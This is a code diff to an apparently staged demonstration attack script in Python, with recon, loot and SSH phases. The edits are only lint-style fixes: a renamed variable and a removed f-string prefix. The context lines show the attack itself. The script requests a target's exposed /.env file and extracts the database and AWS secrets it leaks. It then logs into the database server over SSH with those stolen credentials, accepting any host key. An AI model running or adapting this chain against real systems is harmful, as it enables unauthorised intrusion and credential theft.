@@ -66,7 +66,7 @@ def phase_recon(s):
         r = s.get(WEB + path, allow_redirects=False, timeout=5)
         say(f"  GET {path:<16} {r.status_code}", "d")
         if path == "/.env" and r.ok:
-            say("  .env leaks DB + AWS secrets: " + " ".join(l for l in r.text.splitlines() if l.startswith(("DB_USERNAME", "AWS_ACCESS"))), "y")
+            say("  .env leaks DB + AWS secrets: " + " ".join(ln for ln in r.text.splitlines() if ln.startswith(("DB_USERNAME", "AWS_ACCESS"))), "y")
         pause(0.3)
 
 
@@ -102,7 +102,7 @@ def phase_loot(s):
 
 
 def phase_ssh(creds):
-    say(f"\n[4] SSH into the database server with the leaked password", "b")
+    say("\n[4] SSH into the database server with the leaked password", "b")
     c = paramiko.SSHClient()
     c.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     c.connect(T, SSH_PORT, creds[0], creds[1], look_for_keys=False, allow_agent=False, timeout=10)
